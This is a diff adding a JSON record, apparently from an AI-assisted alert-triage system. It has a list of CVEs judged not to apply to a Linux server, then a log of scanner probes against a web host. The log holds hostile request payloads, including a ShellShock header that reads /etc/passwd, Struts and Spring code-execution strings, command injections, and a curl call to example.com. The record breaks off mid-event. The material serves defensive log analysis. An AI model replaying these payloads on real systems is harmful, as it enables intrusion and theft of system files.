+    "CVE-2023-47246, SysAid Server Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "SysAid Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2024-0012, Palo Alto Networks PAN-OS Management Interface Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Palo Alto Networks PAN-OS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-1212, Progress Kemp LoadMaster OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Progress Kemp LoadMaster isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-12987, DrayTek Vigor Routers OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "DrayTek Vigor Routers isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-1709, ConnectWise ScreenConnect Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "ConnectWise ScreenConnect isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-20439, Cisco Smart Licensing Utility Static Credential Vulnerability": {
+     "quote": "",
+     "because": "Cisco Smart Licensing Utility isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-23692, Rejetto HTTP File Server Improper Neutralization of Special Elements Used in a Template Engine Vulnerability": {
+     "quote": "",
+     "because": "Rejetto HTTP File Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-27198, JetBrains TeamCity Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "JetBrains TeamCity needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2024-28987, SolarWinds Web Help Desk Hardcoded Credential Vulnerability": {
+     "quote": "",
+     "because": "SolarWinds Web Help Desk isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-3272, D-Link Multiple NAS Devices Use of Hard-Coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "D-Link Multiple NAS Devices isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-3273, D-Link Multiple NAS Devices Command Injection Vulnerability": {
+     "quote": "",
+     "because": "D-Link Multiple NAS Devices isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-3400, Palo Alto Networks PAN-OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Palo Alto Networks PAN-OS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-38475, Apache HTTP Server Improper Escaping of Output Vulnerability": {
+     "quote": "",
+     "because": "Apache HTTP Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-38856, Apache OFBiz Incorrect Authorization Vulnerability": {
+     "quote": "",
+     "because": "Apache OFBiz needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2024-41713, Mitel MiCollab Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Mitel MiCollab isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-4358, Progress Telerik Report Server Authentication Bypass by Spoofing Vulnerability": {
+     "quote": "",
+     "because": "only Telerik Report Server on Windows has it, and this is Linux",
+     "covered": true
+    },
+    "CVE-2024-4577, PHP-CGI OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "only PHP on Windows has it, and this is Linux",
+     "covered": true
+    },
+    "CVE-2024-4879, ServiceNow Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "ServiceNow Utah, Vancouver, and Washington DC Now Platform isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-5217, ServiceNow Incomplete List of Disallowed Inputs Vulnerability": {
+     "quote": "",
+     "because": "ServiceNow Utah, Vancouver, and Washington DC Now Platform isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-53704, SonicWall SonicOS SSLVPN Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "SonicWall SonicOS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-55550, Mitel MiCollab Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Mitel MiCollab isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-56145, Craft CMS Code Injection Vulnerability": {
+     "quote": "",
+     "because": "Craft CMS needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2024-5910, Palo Alto Networks Expedition Missing Authentication Vulnerability": {
+     "quote": "",
+     "because": "Palo Alto Networks Expedition isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-6670, Progress WhatsUp Gold SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "only WhatsUp Gold on Windows has it, and this is Linux",
+     "covered": true
+    },
+    "CVE-2024-7399, Samsung MagicINFO 9 Server Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "only MagicINFO 9 Server on Windows has it, and this is Linux",
+     "covered": true
+    },
+    "CVE-2024-7593, Ivanti Virtual Traffic Manager Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Virtual Traffic Manager isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2024-8963, Ivanti Cloud Services Appliance (CSA) Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Cloud Services Appliance (CSA) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-0108, Palo Alto Networks PAN-OS Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Palo Alto Networks PAN-OS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-10035, Fortra GoAnywhere MFT Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Fortra GoAnywhere MFT needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2025-12480, Gladinet Triofox Improper Access Control Vulnerability": {
+     "quote": "",
+     "because": "Gladinet Triofox isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-14611, Gladinet CentreStack and Triofox Hard Coded Cryptographic Vulnerability": {
+     "quote": "",
+     "because": "Gladinet CentreStack and Triofox isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-24893, XWiki Platform Eval Injection Vulnerability": {
+     "quote": "",
+     "because": "XWiki Platform needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2025-25257, Fortinet FortiWeb SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Fortinet FortiWeb isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-2746, Kentico Xperience CMS Authentication Bypass Using an Alternate Path or Channel Vulnerability": {
+     "quote": "",
+     "because": "Kentico Xperience CMS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-2747, Kentico Xperience CMS Authentication Bypass Using an Alternate Path or Channel Vulnerability": {
+     "quote": "",
+     "because": "Kentico Xperience CMS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-31161, CrushFTP Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "CrushFTP isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-3248, Langflow Missing Authentication Vulnerability": {
+     "quote": "",
+     "because": "Langflow isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-4632, Samsung MagicINFO 9 Server Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Samsung MagicINFO 9 Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-47812, Wing FTP Server Improper Neutralization of Null Byte or NUL Character Vulnerability": {
+     "quote": "",
+     "because": "Wing FTP Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-49706, Microsoft SharePoint Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "Microsoft SharePoint isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-5086, Dassault Systèmes DELMIA Apriso Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Dassault Systèmes DELMIA Apriso isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-52691, SmarterTools SmarterMail Unrestricted Upload of File with Dangerous Type Vulnerability": {
+     "quote": "",
+     "because": "SmarterTools SmarterMail isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-53770, Microsoft SharePoint Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Microsoft SharePoint isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-54236, Adobe Commerce and Magento Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "Adobe Commerce and Magento needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2025-55182, Meta React Server Components Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Meta React Server Components is only a part of programs that are written in JavaScript, and none of them is there",
+     "covered": true
+    },
+    "CVE-2025-5777, Citrix NetScaler ADC and Gateway Out-of-Bounds Read Vulnerability": {
+     "quote": "",
+     "because": "Citrix NetScaler ADC and Gateway isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-57819, Sangoma FreePBX Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Sangoma FreePBX needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2025-61882, Oracle E-Business Suite Unspecified Vulnerability": {
+     "quote": "",
+     "because": "Oracle E-Business Suite needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2025-6205, Dassault Systèmes DELMIA Apriso Missing Authorization Vulnerability": {
+     "quote": "",
+     "because": "Dassault Systèmes DELMIA Apriso isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2025-64446, Fortinet FortiWeb Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Fortinet FortiWeb isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-105133, Ahsay AhsayCBS Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "AhsayCBS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-10520, Ivanti Sentry OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Sentry isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-116606, Barracuda Networks Email Security Gateway (ESG) Authentication Bypass Using an Alternate Path or Channel Vulnerability": {
+     "quote": "",
+     "because": "Barracuda Networks Barracuda Email Security Gateway (ESG) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-129448, Apache Roller Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Apache Roller needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2026-20253, Splunk Enterprise Missing Authentication for Critical Function Vulnerability": {
+     "quote": "",
+     "because": "Splunk Enterprise isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-21589, Atlassian Multiple Products Files or Directories Accessible to External Parties Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Multiple Products needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2026-21643, Fortinet FortiClient EMS SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Fortinet FortiClient EMS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-23760, SmarterTools SmarterMail Authentication Bypass Using an Alternate Path or Channel Vulnerability": {
+     "quote": "",
+     "because": "SmarterTools SmarterMail isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-39808, Fortinet FortiSandbox OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Fortinet FortiSandbox isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-42271, BerriAI LiteLLM Command Injection Vulnerability": {
+     "quote": "",
+     "because": "BerriAI LiteLLM isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-48282, Adobe ColdFusion Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Adobe ColdFusion needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2026-56291, Balbooa Forms Unrestricted Upload of File with Dangerous Type Vulnerability": {
+     "quote": "",
+     "because": "Balbooa Forms needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2026-75650, Adobe Commerce and Magento Improper Neutralization of Special Elements Used in a Template Engine Vulnerability": {
+     "quote": "",
+     "because": "Adobe Commerce and Magento needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2026-8037, Progress LoadMaster Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Progress LoadMaster isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-85706, GitLab Community Edition and Enterprise Edition Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "GitLab Community Edition and Enterprise Edition isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-88771, Citrix NetScaler Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "Citrix NetScaler isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2026-9082, Drupal Core SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Drupal Core needs PHP, and the text says that this isn't there",
+     "covered": true
+    }
+   }
+  }
+ ],
+ "decided_after": 13.3,
+ "seconds": 13.3,
+ "model": "gemma4:e4b",
+ "events": [
+  {
+   "time": "2027-01-21 06:14:59",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness ShellShock - Remote Code Execution (CVE-2014-6271) at port 80 of WEB01 (10.10.20.10); the server answered 200: a normal answer, which doesn't say whether it worked (18 times)",
+   "number": 1,
+   "member": "",
+   "group": "",
+   "message": "GET / at 10.10.20.10 Referer: () { ignored; }; echo Content-Type: text/html; echo ; /bin/cat /etc/passwd"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Apache Struts 2 - Remote Command Execution (CVE-2017-5638) at port 80 of WEB01 (10.10.20.10); the server answered 200: a normal answer, which doesn't say whether it worked",
+   "number": 2,
+   "member": "",
+   "group": "",
+   "message": "GET / at 10.10.20.10 Content-Type: %{(#test='multipart/form-data').(#container=#context['com.opensymphony.xwork2.Acti"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness ZyXel USG - Hardcoded Credentials (CVE-2020-29583) at port 80 of WEB01 (10.10.20.10); the server answered 200: a normal answer, which doesn't say whether it worked",
+   "number": 3,
+   "member": "",
+   "group": "",
+   "message": "GET /?username=zyfwp&password=PrOw!aN_fXp at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:03",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness F5 BIG-IP - Unauthenticated RCE via AJP Smuggling (CVE-2023-46747) at port 80 of WEB01 (10.10.20.10); the server answered 501: an error",
+   "number": 4,
+   "member": "",
+   "group": "",
+   "message": "POST /tmui/login.jsp at 10.10.20.10 Transfer-Encoding: chunked, chunked"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Craft CMS - Remote Code Execution via Template Path Manipulation (CVE-2024-56145) at port 80 of WEB01 (10.10.20.10); the server answered 200: a normal answer, which doesn't say whether it worked",
+   "number": 5,
+   "member": "",
+   "group": "",
+   "message": "GET /?--configPath=/nuclei_test/5559951081 at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:14:59",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness InduSoft Web Studio NTWebServer - Directory Traversal (CVE-2014-0780) at port 80 of WEB01 (10.10.20.10); the server answered 400: I don't understand this",
+   "number": 6,
+   "member": "",
+   "group": "",
+   "message": "GET //../../../../../../../../boot.ini at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:14:59",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Primetek Primefaces 5.x - Remote Code Execution (CVE-2017-1000486) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 7,
+   "member": "",
+   "group": "",
+   "message": "POST /javax.faces.resource/dynamiccontent.properties.xhtml at 10.10.20.10 in the body: pfdrt=sc&ln=primefaces&pfdrid=uMKljPgnOTVxmOB%2BH6%2FQEPW9ghJMGL3PRdkfmbiiPkUDzOAoSQnmBt4dYyjvjGhVbBkVHj5xLXXC"
+  },
+  {
+   "time": "2027-01-21 06:14:59",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution (CVE-2013-2251) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (9 times)",
+   "number": 8,
+   "member": "",
+   "group": "",
+   "message": "GET /index.action?redirect:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{'sh','-c','id'})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%... at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:14:59",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Apache Struts 2.0.0-2.5.25 - Remote Code Execution (CVE-2020-17530) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (10 times)",
+   "number": 9,
+   "member": "",
+   "group": "",
+   "message": "GET /index.action?redirect:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{'sh','-c','id'})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%... at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Jboss Application Server - Remote Code Execution (CVE-2017-12149) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (3 times)",
+   "number": 10,
+   "member": "",
+   "group": "",
+   "message": "POST /invoker/EJBInvokerServlet/ at 10.10.20.10 in the body: \\xac\\xed\\x00\\x05sr\\x00\\x13java.util.ArrayListx\\x81\\xd2\\x1d\\x99\\xc7a\\x9d\\x03\\x00\\x01I\\x00\\x04sizexp\\x00\\x00\\x00\\x02w\\x04\\x00\\x00\\x00\\x02t\\x00\\x09element 1t\\x00\\x09element 2x"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness JBoss JMX/Web Console - Authentication Bypass via HTTP Verb Tampering (CVE-2010-0738) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 11,
+   "member": "",
+   "group": "",
+   "message": "HEAD /jmx-console/HtmlAdaptor?action=inspectMBean&name=jboss.system:type=ServerInfo at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Apache Struts2 S2-053 - Remote Code Execution (CVE-2017-9791) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 12,
+   "member": "",
+   "group": "",
+   "message": "POST /integration/saveGangster.action at 10.10.20.10 in the body: name=%{(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm)"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Spring Data Commons - Remote Code Execution (CVE-2018-1273) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (2 times)",
+   "number": 13,
+   "member": "",
+   "group": "",
+   "message": "POST /account at 10.10.20.10 in the body: name[#this.getClass().forName('java.lang.Runtime').getRuntime().exec('cat%20%2Fetc%2Fpasswd')]=porqm"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Adobe ColdFusion - Unrestricted File Upload Remote Code Execution (CVE-2018-15961) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 14,
+   "member": "",
+   "group": "",
+   "message": "POST /cf_scripts/scripts/ajax/ckeditor/plugins/filemanager/upload.cfm at 10.10.20.10 in the body: <%@ page import=\"java.util.*,java.io.*\"%>"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness PRTG Network Monitor - Local File Inclusion (CVE-2018-19410) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 15,
+   "member": "",
+   "group": "",
+   "message": "POST /public/login.htm?file=/api/addusers.htm at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness PHPUnit - Remote Code Execution (CVE-2017-9841) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (17 times)",
+   "number": 16,
+   "member": "",
+   "group": "",
+   "message": "GET /vendor/phpunit/src/Util/PHP/eval-stdin.php at 10.10.20.10 in the body: <?php echo md5(\"CVE-2017-9841\");?>"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Palo Alto Network PAN-OS - Remote Code Execution (CVE-2017-15944) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 17,
+   "member": "",
+   "group": "",
+   "message": "GET /esp/cms_changeDeviceContext.esp?device=aaaaa:a%27\";user|s.\"1337\"; at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Drupal - Remote Code Execution (CVE-2018-7600) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (2 times)",
+   "number": 18,
+   "member": "",
+   "group": "",
+   "message": "POST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness PHP-FPM Path Info Buffer Underflow - Remote Code Execution (CVE-2019-11043) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (2 times)",
+   "number": 19,
+   "member": "",
+   "group": "",
+   "message": "GET /index.php/%0a at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Kentico CMS Insecure Deserialization Remote Code Execution (CVE-2019-10068) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 20,
+   "member": "",
+   "group": "",
+   "message": "POST /CMSPages/Staging/SyncServer.asmx/ProcessSynchronizationTaskData at 10.10.20.10 in the body: ecurity.ClaimsIdentity.actor id=\"ref-2\" xmlns=\"\" xsi:type=\"xsd:string\">AAEAAAD/////AQAAAAAAAAAMAgAAAElTeXN0ZW0sIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQd"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Apache ActiveMQ Fileserver - Arbitrary File Write (CVE-2016-3088) at port 80 of WEB01 (10.10.20.10); the server answered 405: no",
+   "number": 21,
+   "member": "",
+   "group": "",
+   "message": "PUT /fileserver/3O1GdXrwoBX4FbtAiF02Y4qw3o7.txt at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness VMware NSX SD-WAN Edge - Command Injection (CVE-2018-6961) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (2 times)",
+   "number": 22,
+   "member": "",
+   "group": "",
+   "message": "POST /scripts/ajaxPortal.lua at 10.10.20.10 in the body: destination=8.8.8.8`id`&source=ge1&test=TRACEROUTE&requestTimeout=900&auth_token=&_cmd=run_diagnostic"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Atlassian Crowd and Crowd Data Center - Unauthenticated Remote Code Execution (CVE-2019-11580) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 23,
+   "member": "",
+   "group": "",
+   "message": "POST /crowd/admin/uploadplugin.action at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness eMerge E3 1.00-06 - Remote Code Execution (CVE-2019-7256) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 24,
+   "member": "",
+   "group": "",
+   "message": "GET /card_scan.php?No=30&ReaderNo=%60cat%20/etc/passwd%20%3E%20VKqXJyNLIQ.txt%60 at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness nostromo 1.9.6 - Remote Code Execution (CVE-2019-16278) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 25,
+   "member": "",
+   "group": "",
+   "message": "POST /.%0d./.%0d./.%0d./.%0d./bin/sh at 10.10.20.10 in the body: echo"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Atlassian Confluence Server - Path Traversal (CVE-2019-3396) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 26,
+   "member": "",
+   "group": "",
+   "message": "POST /rest/tinymce/1/macro/preview at 10.10.20.10 in the body: :\"https://www.viddler.com/v/23464dc5\",\"width\":\"1000\",\"height\":\"1000\",\"_template\":\"../web.xml\"}}}"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Sonatype Nexus Repository Manager  <3.15.0 - Remote Code Execution (CVE-2019-7238) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 27,
+   "member": "",
+   "group": "",
+   "message": "POST /service/extdirect at 10.10.20.10 in the body: e\": \"function(x, y, z, c, integer, defineClass){   c=1.class.forName('java.lang.Character');   integer=1.class;   x='cafebabe0000003100ae0a001f00560a005700580a0"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Synacor Zimbra Collaboration <8.7.11p10 - XML External Entity Injection (CVE-2019-9670) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 28,
+   "member": "",
+   "group": "",
+   "message": "POST /Autodiscover/Autodiscover.xml at 10.10.20.10 in the body: <!DOCTYPE xxe ["
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Citrix SD-WAN and NetScaler SD-WAN - SQL Injection (CVE-2019-12989) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 29,
+   "member": "",
+   "group": "",
+   "message": "POST /sdwan/nitro/v1/config/get_package_file?action=file_download at 10.10.20.10 in the body: {\"get_package_file\": {\"site_name\": \"test' union select md5(999999999), 'x', 'y', 'z' #\",\"appliance_type\": \"primary\",\"package_type\": \"a"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Webmin <= 1.920 - Unauthenticated Remote Command Execution (CVE-2019-15107) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 30,
+   "member": "",
+   "group": "",
+   "message": "POST /password_change.cgi at 10.10.20.10 in the body: user=rootxx&pam=&old=test|cat /etc/passwd&new1=test2&new2=test2&expired=2"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness MobileIron Core & Connector <= v10.6 & Sentry <= v9.8 - Remote Code Execution (CVE-2020-15505) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 31,
+   "member": "",
+   "group": "",
+   "message": "POST /mifs/.;/services/LogService at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness DrayTek Vigor - Command Injection (CVE-2020-15415) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 32,
+   "member": "",
+   "group": "",
+   "message": "POST /cgi-bin/mainfunction.cgi/cvmcfgupload?1=2 at 10.10.20.10 in the body: Content-Disposition: form-data; name=\"abc\"; filename=\"t';id;echo '1_\""
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Roundcube Webmail - Command Injection (CVE-2020-12641) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page (2 times)",
+   "number": 33,
+   "member": "",
+   "group": "",
+   "message": "POST /installer/index.php at 10.10.20.10 in the body: enigma&_plugins_zipdownload=zipdownload&submit=UPDATE+CONFIG&G&_im_convert_path=curl+http%3a//example.com"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness SAP Solution Manager 7.2 - Remote Command Execution (CVE-2020-6207) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 34,
+   "member": "",
+   "group": "",
+   "message": "POST /EemAdminService/EemAdmin at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:00",
+   "address": "203.0.113.41",
+   "account": "",
